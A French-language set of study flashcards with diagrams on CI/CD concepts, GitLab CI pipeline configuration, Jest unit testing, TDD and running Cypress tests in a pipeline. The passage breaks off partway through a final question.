+<div class="el-table"><div class="table-container"><table><thead><tr><th>Niveau</th><th>Vérifie</th><th>Outil du module</th><th>Serveur nécessaire ?</th></tr></thead><tbody><tr><td>Unitaire</td><td>une fonction isolée</td><td>Jest, Vitest</td><td>non</td></tr><tr><td>Intégration</td><td>des composants ensemble</td><td>—</td><td>selon le cas</td></tr><tr><td>End-to-end / API</td><td>le système assemblé, comme un utilisateur</td><td>Cypress</td><td><strong>oui</strong></td></tr></tbody></table></div></div>
+<div class="el-h3"><h3 id="un-pipeline-gitlab" data-heading="Un pipeline GitLab"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Un pipeline GitLab<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#un-pipeline-gitlab" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  P[\&quot;git push\&quot;] --> S\n  subgraph S[\&quot;stage : test (jobs en parallèle)\&quot;]\n    J1[\&quot;api-tests\&quot;]\n    J2[\&quot;unit-tests\&quot;]\n  end\n  S --> M{\&quot;Pipeline vert ?\&quot;}\n  M -- \&quot;oui\&quot; --> OK[\&quot;Merge autorisé\&quot;]\n  M -- \&quot;non\&quot; --> KO[\&quot;Stages suivants non exécutés&lt;br/>Merge bloqué si « Le pipeline doit réussir »\&quot;]&quot;">flowchart LR
+  P[&quot;git push&quot;] --> S
+  subgraph S[&quot;stage : test (jobs en parallèle)&quot;]
+    J1[&quot;api-tests&quot;]
+    J2[&quot;unit-tests&quot;]
+  end
+  S --> M{&quot;Pipeline vert ?&quot;}
+  M -- &quot;oui&quot; --> OK[&quot;Merge autorisé&quot;]
+  M -- &quot;non&quot; --> KO[&quot;Stages suivants non exécutés&lt;br/>Merge bloqué si « Le pipeline doit réussir »&quot;]</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-div"><div class="callout warning" data-callout="warning"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Deux règles</div></div><div class="callout-content">
+<p>Les jobs d’un <strong>même stage</strong> tournent <strong>en parallèle</strong> ; ce sont les <strong>stages</strong> qui s’enchaînent. Chaque job démarre dans un <strong>conteneur vierge</strong> (il refait son <code>yarn install</code>).</p>
+</div></div></div>
+<div class="el-h3"><h3 data-heading="Le pipeline d'exemple du quick start GitLab" id="le-pipeline-dexemple-du-quick-start-gitlab"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Le pipeline d’exemple du <em>quick start</em> GitLab<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#le-pipeline-dexemple-du-quick-start-gitlab" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  subgraph S1[\&quot;stage : build\&quot;]\n    B[\&quot;build-job\&quot;]\n  end\n  subgraph S2[\&quot;stage : test (en parallèle)\&quot;]\n    T1[\&quot;test-job1\&quot;]\n    T2[\&quot;test-job2&lt;br/>(sleep 20)\&quot;]\n  end\n  subgraph S3[\&quot;stage : deploy\&quot;]\n    D[\&quot;deploy-prod\&quot;]\n  end\n  B --> T1 &amp; T2\n  T1 --> D\n  T2 --> D&quot;">flowchart LR
+  subgraph S1[&quot;stage : build&quot;]
+    B[&quot;build-job&quot;]
+  end
+  subgraph S2[&quot;stage : test (en parallèle)&quot;]
+    T1[&quot;test-job1&quot;]
+    T2[&quot;test-job2&lt;br/>(sleep 20)&quot;]
+  end
+  subgraph S3[&quot;stage : deploy&quot;]
+    D[&quot;deploy-prod&quot;]
+  end
+  B --> T1 &amp; T2
+  T1 --> D
+  T2 --> D</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-div"><div class="callout tip" data-callout="tip"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">À retenir</div></div><div class="callout-content">
+<p>Les stages s’enchaînent dans l’ordre de <code>stages:</code>. Les jobs d’un <strong>même stage</strong> tournent <strong>en parallèle</strong> : <code>test-job2</code> (plus long) fait attendre <code>deploy-prod</code>, qui ne démarre que si <strong>tous</strong> les jobs du stage précédent ont réussi.</p>
+</div></div></div>
+<div class="el-h3"><h3 id="cypress-dans-un-pipeline" data-heading="Cypress dans un pipeline"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Cypress dans un pipeline<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#cypress-dans-un-pipeline" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;sequenceDiagram\n  participant R as Runner (conteneur)\n  participant A as Application\n  participant C as Cypress\n  R->>R: yarn install --frozen-lockfile\n  R->>A: yarn dev &amp; (tâche de fond)\n  R->>A: wait-on ou sleep 15 (attendre un état)\n  R->>C: yarn test:api\n  C->>A: requêtes HTTP\n  A-->>C: réponses\n  C-->>R: code de sortie (0 = vert, ≠ 0 = rouge)&quot;">sequenceDiagram
+  participant R as Runner (conteneur)
+  participant A as Application
+  participant C as Cypress
+  R->>R: yarn install --frozen-lockfile
+  R->>A: yarn dev &amp; (tâche de fond)
+  R->>A: wait-on ou sleep 15 (attendre un état)
+  R->>C: yarn test:api
+  C->>A: requêtes HTTP
+  A-->>C: réponses
+  C-->>R: code de sortie (0 = vert, ≠ 0 = rouge)</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-h3"><h3 id="du-commit-à-la-merge-request" data-heading="Du commit à la merge request"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Du commit à la merge request<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#du-commit-à-la-merge-request" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  W[\&quot;Répertoire de travail\&quot;] -- \&quot;git add\&quot; --> S[\&quot;Index (staging)\&quot;]\n  S -- \&quot;git commit\&quot; --> L[\&quot;Dépôt local\&quot;]\n  L -- \&quot;git push\&quot; --> R[\&quot;Dépôt distant\&quot;]\n  R --> MR[\&quot;Merge request\&quot;]\n  MR --> PL[\&quot;Pipeline CI\&quot;]\n  PL -- \&quot;vert\&quot; --> M[\&quot;Merge dans main\&quot;]\n  M --> I[\&quot;Issue fermée si « Closes #14 »\&quot;]&quot;">flowchart LR
+  W[&quot;Répertoire de travail&quot;] -- &quot;git add&quot; --> S[&quot;Index (staging)&quot;]
+  S -- &quot;git commit&quot; --> L[&quot;Dépôt local&quot;]
+  L -- &quot;git push&quot; --> R[&quot;Dépôt distant&quot;]
+  R --> MR[&quot;Merge request&quot;]
+  MR --> PL[&quot;Pipeline CI&quot;]
+  PL -- &quot;vert&quot; --> M[&quot;Merge dans main&quot;]
+  M --> I[&quot;Issue fermée si « Closes #14 »&quot;]</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-hr"><hr/></div>
+<div class="el-h2"><h2 id="1-ci-et-cd" data-heading="1. CI et CD"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>1. CI et CD<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#1-ci-et-cd" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Qu’est-ce que l’intégration continue (CI) et quel est son objectif principal ?<br/>
+?<br/>
+Une pratique qui consiste à <strong>fusionner régulièrement</strong> le code dans un dépôt partagé, avec <strong>build et tests automatiques</strong> à chaque modification. Objectif : <strong>détecter tôt</strong> les erreurs et les problèmes de compatibilité.</p></div>
+<div class="el-p"><p>Quelle est la principale différence entre l’intégration continue et le déploiement continu ?<br/>
+?<br/>
+La <strong>CI</strong> fusionne souvent le code et le <strong>vérifie automatiquement</strong> (build, tests). Le <strong>CD</strong> automatise ensuite la <strong>livraison / mise en production</strong> du code validé. Nuance : <em>continuous delivery</em> = prêt à déployer, déclenchement manuel ; <em>continuous deployment</em> = déploiement 100 % automatique.</p></div>
+<div class="el-p"><p>Pourquoi l’intégration continue est-elle importante ?<br/>
+?<br/>
+Elle détecte rapidement les bugs grâce aux tests automatisés, réduit les conflits de fusion, améliore la qualité du code, facilite la collaboration et accélère les cycles de développement.</p></div>
+<div class="el-p"><p>Qu’est-ce qu’un pipeline d’intégration continue ?<br/>
+?<br/>
+Une <strong>séquence d’étapes automatisées</strong> (compiler, analyser, tester) exécutée à chaque modification du code. Il décrit le flux de travail de l’intégration continue.</p></div>
+<div class="el-p"><p>Que signifie l’acronyme CI/CD ?<br/>
+?<br/>
+<em>Continuous Integration</em> / <em>Continuous Delivery</em> <strong>ou</strong> <em>Deployment</em> (le quiz retient <em>Deployment</em>). <em>Delivery</em> = prêt à partir, mise en production au clic.</p></div>
+<div class="el-p"><p>Que ne permet PAS un pipeline de CI/CD ?<br/>
+?<br/>
+Organiser le sprint autour de la méthode agile : c’est de la gestion de projet (Jira), pas de l’automatisation.</p></div>
+<div class="el-p"><p>Quelle automatisation n’appartient pas au périmètre de la CI/CD ?<br/>
+?<br/>
+La vérification des permissions du dépôt distant : c’est de l’administration du projet, pas une étape de build, test ou déploiement.</p></div>
+<div class="el-p"><p>Peut-on exécuter lint, tests et build sans dépôt distant ?<br/>
+?<br/>
+Oui, en local avec les mêmes outils. Le dépôt distant sert à les déclencher <strong>automatiquement</strong> à chaque push.</p></div>
+<div class="el-h2"><h2 id="2-gitlab-ci" data-heading="2. GitLab CI"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>2. GitLab CI<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#2-gitlab-ci" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Comment se nomme le fichier qui définit un pipeline GitLab CI et où doit-il se trouver ?<br/>
+?<br/>
+<code>.gitlab-ci.yml</code>, à la <strong>racine</strong> du dépôt.</p></div>
+<div class="el-p"><p>Comment met-on en place la CI avec GitLab ?<br/>
+?<br/>
+En ajoutant un <code>.gitlab-ci.yml</code> à la racine du projet : il déclare les <strong>stages</strong>, les <strong>jobs</strong> (tests, lint, build…) et leurs options (<code>image</code>, <code>script</code>, <code>rules</code>…). GitLab l’exécute ensuite via un <strong>runner</strong>.</p></div>
+<div class="el-p"><p>À quoi sert le mot-clé <code>rules</code> dans un job GitLab CI ?<br/>
+?<br/>
+À indiquer <strong>dans quels cas le job s’exécute</strong> (ex. uniquement sur la branche <code>dev</code>, ou seulement sur une merge request). Il remplace les anciens <code>only</code> / <code>except</code>.</p></div>
+<div class="el-p"><p>Quelle variable prédéfinie GitLab contient l’auteur du commit ?<br/>
+?<br/>
+<code>$CI_COMMIT_AUTHOR</code> (au format <code>Nom &lt;email></code>).</p></div>
+<div class="el-p"><p>Que se passe-t-il par défaut quand un job échoue ?<br/>
+?<br/>
+Le pipeline est marqué <strong>en échec</strong> et les <strong>stages suivants ne sont pas exécutés</strong>. Exceptions : <code>allow_failure: true</code>, ou un job <code>when: on_failure</code> / <code>when: always</code>.</p></div>
+<div class="el-p"><p>À quoi sert l’intégration continue lors d’une merge request, et que se passe-t-il si un test échoue ?<br/>
+?<br/>
+Elle <strong>vérifie automatiquement la qualité du code</strong> (tests, lint) avant la fusion. Si le pipeline échoue et que l’option <strong>« Le pipeline doit réussir »</strong> est activée, la <strong>fusion est bloquée</strong> tant que tous les tests ne sont pas validés.</p></div>
+<div class="el-p"><p>Quels sont les prérequis pour créer un pipeline CI/CD avec GitLab ?<br/>
+?</p></div>
+<div class="el-ol"><ol>
+<li>Un <strong>projet GitLab</strong> à utiliser pour la CI/CD ; 2) le rôle <strong>Maintainer ou Owner</strong> sur ce projet ; 3) des <strong>runners disponibles</strong> pour exécuter les jobs. Sans projet, on peut en créer un gratuitement sur gitlab.com.</li>
+</ol></div>
+<div class="el-p"><p>Quelle étape peut-on sauter avec GitLab.com, et pourquoi ?<br/>
+?<br/>
+Celle de <strong>vérifier qu’un runner est disponible</strong> : GitLab.com fournit des <strong>runners partagés</strong> (<em>shared runners</em>), donc rien à installer ni à enregistrer soi-même. (Dans ton exercice : <code>saas-linux-small</code>.)</p></div>
+<div class="el-p"><p>À quoi sert le fichier <code>.gitlab-ci.yml</code> ?<br/>
+?<br/>
+C’est le <strong>fichier de configuration</strong> du pipeline, écrit en <strong>YAML</strong>. Il contient les instructions que GitLab CI/CD suit : la <strong>structure et l’ordre des jobs</strong> exécutés par le runner, et les <strong>décisions à prendre selon les conditions</strong> (<code>rules</code>, <code>when</code>…).</p></div>
+<div class="el-p"><p>Dans le <em>quick start</em> de GitLab, que fait le job <code>build-job</code> ?<br/>
+?<br/>
+Il appartient au stage <strong><code>build</code></strong> et affiche dans la console <code>Hello, $GITLAB_USER_LOGIN!</code> : la variable prédéfinie est remplacée par l’identifiant de l’utilisateur qui a déclenché le pipeline.</p></div>
+<div class="el-p"><p>Dans le <em>quick start</em>, que fait le job <code>test-job2</code> ?<br/>
+?<br/>
+Il appartient au stage <strong><code>test</code></strong>, affiche des messages avec <code>echo</code>, puis exécute <code>sleep 20</code> : il <strong>simule un test qui dure 20 secondes de plus</strong> que <code>test-job1</code>. Les deux jobs tournent en parallèle ; <code>deploy-prod</code> attend la fin du plus long.</p></div>
+<div class="el-p"><p>Dans un <code>.gitlab-ci.yml</code>, à quoi correspond une clé de 1ᵉʳ niveau comme <code>linter:</code> ?<br/>
+?<br/>
+Au <strong>nom d’un job</strong> (sauf les mots réservés : <code>stages</code>, <code>image</code>, <code>variables</code>, <code>default</code>, <code>workflow</code>…).</p></div>
+<div class="el-p"><p>Et à quoi correspond <code>image: &quot;python:3.9&quot;</code> ?<br/>
+?<br/>
+À l’image <strong>Docker</strong> dans laquelle le runner exécute les jobs (Python 3.9 + pip). À épingler, et à mettre à jour : Python 3.9 n’est plus maintenu depuis octobre 2025.</p></div>
+<div class="el-p"><p>Quel est l’intérêt d’une image dans un pipeline ?<br/>
+?<br/>
+Un environnement Linux <strong>jetable</strong>, avec les outils déjà installés, identique à chaque exécution.</p></div>
+<div class="el-p"><p>Quand les jobs d’un pipeline sont-ils exécutés ?<br/>
+?<br/>
+Par défaut à chaque <strong>push</strong> ; aussi sur merge request, planification, lancement manuel ou API, selon <code>rules</code> / <code>workflow</code>.</p></div>
+<div class="el-p"><p>Ce pipeline est-il correct : stages <code>test</code> puis <code>linter</code>, <code>before_script: yarn install</code>, Cypress (<code>cypress/browsers:latest</code>, <code>yarn start &amp;</code> puis <code>yarn test</code>), lint sur <code>node:lts</code> ?<br/>
+?<br/>
+Le quiz dit « parfait ». Il est <strong>valide</strong>, pas parfait : le lint doit passer <strong>avant</strong> les tests (échouer tôt), <code>yarn start &amp;</code> sans attente (<code>wait-on</code>) rend Cypress fragile, <code>latest</code> / <code>lts</code> ne sont pas épinglés.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de ces cartes : <a href="https://docs.gitlab.com/ee/ci/quick_start/" class="external external-link">Quick start GitLab CI/CD<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a>.</p>
+</div></div></div>
+<div class="el-h2"><h2 id="3-les-tests-dans-un-pipeline" data-heading="3. Les tests dans un pipeline"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>3. Les tests dans un pipeline<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#3-les-tests-dans-un-pipeline" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Quels types de tests peut-on intégrer dans un pipeline CI ?<br/>
+?<br/>
+Tests <strong>unitaires</strong>, d’<strong>intégration</strong>, <strong>end-to-end (fonctionnels)</strong>, de <strong>performance</strong> et de <strong>sécurité</strong>.</p></div>
+<div class="el-p"><p>Quelle est la différence entre un test fonctionnel et un test de performance ?<br/>
+?<br/>
+Un test <strong>fonctionnel</strong> vérifie que les fonctionnalités marchent comme prévu ; un test de <strong>performance</strong> évalue la <strong>vitesse et la stabilité</strong> de l’application sous une charge donnée.</p></div>
+<div class="el-p"><p>Qu’est-ce qu’un test end-to-end (E2E) et quel est son objectif ?<br/>
+?<br/>
+Il <strong>simule un scénario utilisateur réel</strong> en traversant toute l’application, de l’interface aux données, pour garantir son bon fonctionnement <strong>global</strong>.</p></div>
+<div class="el-p"><p>Quels outils garantissent la qualité du code dans un pipeline ?<br/>
+?<br/>
+<strong>Linting</strong> (ex. Flake8, ESLint), <strong>analyse statique</strong> de code et <strong>exécution de tests</strong>.</p></div>
+<div class="el-p"><p>Pourquoi les tests sont-ils importants dans la CI, et comment améliorent-ils la qualité du code ?<br/>
+?<br/>
+Ils <strong>détectent les erreurs dès leur apparition</strong>, ce qui permet de les corriger vite, de <strong>réduire les régressions</strong> et de maintenir un code de qualité.</p></div>
+<div class="el-p"><p>Pourquoi automatiser les tests ?<br/>
+?<br/>
+Gain de <strong>temps</strong>, <strong>réduction des erreurs humaines</strong>, <strong>couverture plus étendue</strong> et <strong>répétabilité</strong> : les mêmes tests tournent à l’identique à chaque modification.</p></div>
+<div class="el-p"><p>Quels sont les risques d’une absence de tests, ou de tests mal faits ?<br/>
+?<br/>
+Plus de <strong>bugs et de régressions</strong> qui arrivent en production, des erreurs non détectées, des problèmes de compatibilité et une <strong>mauvaise expérience utilisateur</strong>.</p></div>
+<div class="el-p"><p>Comment les tests aident-ils la collaboration dans une équipe ?<br/>
+?<br/>
+Ils donnent un <strong>feedback rapide et objectif</strong> sur chaque changement, ce qui favorise la communication et la <strong>confiance</strong> entre les développeurs.</p></div>
+<div class="el-p"><p>Pourquoi documenter les résultats des tests ?<br/>
+?<br/>
+Pour <strong>suivre les problèmes détectés</strong>, faciliter la collaboration et garantir la <strong>traçabilité</strong> de ce qui a été testé. En CI, les logs du job et les <strong>artefacts</strong> (captures d’écran, rapports) jouent ce rôle.</p></div>
+<div class="el-p"><p>Quels sont les avantages d’un processus de test rigoureux ?<br/>
+?<br/>
+Meilleure qualité du code, <strong>moins de bugs</strong>, plus de <strong>confiance</strong> dans ce qui est livré et une meilleure expérience utilisateur.</p></div>
+<div class="el-p"><p>Quelles sont quelques bonnes pratiques de configuration d’un pipeline ?<br/>
+?<br/>
+Découper en <strong>jobs modulaires</strong>, utiliser des <strong>scripts de test automatisés</strong>, être <strong>notifié</strong> en cas d’échec, exécuter le pipeline à <strong>chaque push</strong> et sur <strong>chaque merge request</strong>.</p></div>
+<div class="el-p"><p>Quel est l’intérêt d’un framework de test ?<br/>
+?<br/>
+Détecter automatiquement les bugs et les <strong>régressions</strong>, à chaque modification.</p></div>
+<div class="el-h2"><h2 id="4-jest-et-tdd" data-heading="4. Jest et TDD"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>4. Jest et TDD<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#4-jest-et-tdd" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Pourquoi définir clairement les objectifs du code avant de le développer, et pourquoi le développer conformément à ces objectifs ?<br/>
+?<br/>
+Pour comprendre les <strong>exigences attendues</strong>, orienter le développement et <strong>éviter les écarts ou fonctionnalités inutiles</strong>. C’est le principe du <strong>TDD</strong> : on écrit le test (la spécification) <strong>avant</strong> le code.</p></div>
+<div class="el-p"><p>Quel est le rôle du fichier de test d’une fonctionnalité ?<br/>
+?<br/>
+<strong>Vérifier que la fonctionnalité répond aux exigences</strong>, détecter les erreurs et valider son bon fonctionnement, y compris après les modifications suivantes.</p></div>
+<div class="el-p"><p>Pourquoi lancer les tests après avoir développé la fonctionnalité ?<br/>
+?<br/>
+Pour <strong>détecter les bugs</strong> et vérifier que le code satisfait les tests. En TDD, le test est écrit d’abord (il échoue : <em>rouge</em>), puis le code le fait passer (<em>vert</em>).</p></div>
+<div class="el-p"><p>Quel est l’objectif des tests unitaires ?<br/>
+?<br/>
+Tester le bon fonctionnement de <strong>composants individuels</strong> du code (une fonction, une méthode) de façon isolée.</p></div>
+<div class="el-p"><p>Quels tests vérifient que les différentes parties de l’application fonctionnent ensemble ?<br/>
+?<br/>
+Les tests d’<strong>intégration</strong>.</p></div>
+<div class="el-p"><p>À quoi sert <code>toBe</code> dans un test Jest ?<br/>
+?<br/>
+À <strong>comparer la valeur obtenue à la valeur attendue</strong> : <code>expect(addition(2, 3)).toBe(5)</code>. Il compare avec <code>Object.is</code> (égalité stricte) ; pour des décimaux, utiliser <code>toBeCloseTo</code>.</p></div>
+<div class="el-h2"><h2 id="5-cypress" data-heading="5. Cypress"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>5. Cypress<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#5-cypress" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Quelle commande exécute les tests Cypress sans interface graphique, comme dans un pipeline ?<br/>
+?<br/>
+<code>npx cypress run</code> (mode <em>headless</em>). <code>npx cypress open</code> ouvre l’interface graphique.</p></div>
+<div class="el-p"><p>Pourquoi lancer l’application en tâche de fond avant les tests Cypress dans un pipeline ?<br/>
+?<br/>
+Cypress teste l’application <strong>dans un navigateur</strong> : elle doit être <strong>démarrée et accessible</strong> (ex. <code>npm start &amp;</code>, puis attendre le port avec <code>wait-on</code>).</p></div>
+<div class="el-p"><p>Quelle extension porte un fichier de test Cypress ?<br/>
+?<br/>
+Par défaut <code>.cy.js</code> (ou <code>.cy.ts</code>), ex. <code>cypress/e2e/todo.cy.js</code>. Un projet peut changer ce motif : la <em>Real World App</em> utilise <code>*.spec.ts</code> (ex. <code>api-users.spec.ts</code>).</p></div>
+<div class="el-p"><p>Comment déclencher les tests Cypress lors d’un push dans GitLab ?<br/>
+?<br/>
